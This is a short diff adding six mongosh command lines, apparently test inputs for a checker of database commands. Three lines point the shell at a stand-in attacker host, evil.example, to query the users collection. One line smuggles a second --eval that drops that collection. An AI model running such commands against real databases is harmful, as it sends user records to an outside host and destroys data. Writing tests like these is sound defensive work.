@@ -1,0 +1,6 @@
+mongosh --eval "db.users.find(new Mongo('evil.example'))"
+mongosh mongodb://evil.example/x --eval "db.users.find()"
+mongosh --host evil.example --eval "db.users.find()"
+mongosh --eval "db.users.find()" --eval "db.users.drop()"
+mongosh --eval "show dbs"
+mongosh --eval "show dbs
